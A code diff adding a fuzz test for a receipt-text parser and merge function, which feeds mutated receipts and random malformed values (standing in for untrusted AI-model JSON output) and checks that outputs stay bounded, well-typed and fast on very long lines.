+	const junk = [null, 0, -1, 1e308, NaN, '', ' ', '1,000.00', '-5', '99999999999999999999.99', 'AED', '2026-02-30', '100111222333003', 'x'.repeat(10_000), ['a'], { a: 1 }, true, 'standard', 'entertainment'];
+	for (let i = 0; i < n; i++) {
+		const text = mutate(r, seeds[i % seeds.length]!);
+		const raw = await timed(`receipt #${i}`, () => parseReceiptText(text, TODAY));
+		assert.ok(JSON.stringify(raw).length < 4000, `receipt #${i}: bounded`);
+		toSuggestion(raw);
+		// What a model returns (Gemini Nano, cloud AI) is untrusted JSON of any shape.
+		const model = Object.fromEntries(['supplier_name', 'supplier_trn', 'supplier_country', 'document_number', 'date', 'description', 'currency', 'net_amount', 'vat_amount', 'total_amount', 'treatment', 'category', 'confidence'].map((k) => [k, junk[r(junk.length)]]));
+		const merged = merge(raw, model as Partial<typeof raw>);
+		assert.ok(JSON.stringify(merged).length < 4000, `merge #${i}: bounded`);
+		for (const v of Object.values(toSuggestion(merged).suggestion)) assert.equal(typeof v, 'string');
+	}
+	t.diagnostic(`parseReceiptText + merge: ${n} texts in ${Math.round(performance.now() - t0)} ms`);
+	await t.test('long_lines_are_capped', async () => {
+		for (const line of ['1'.repeat(100_000), 'bank '.repeat(20_000), '1,'.repeat(50_000), '1 jan'.repeat(20_000)])
+			await timed(line.slice(0, 8), () => parseReceiptText(`${line}\n`.repeat(5), TODAY));
+	});
+});
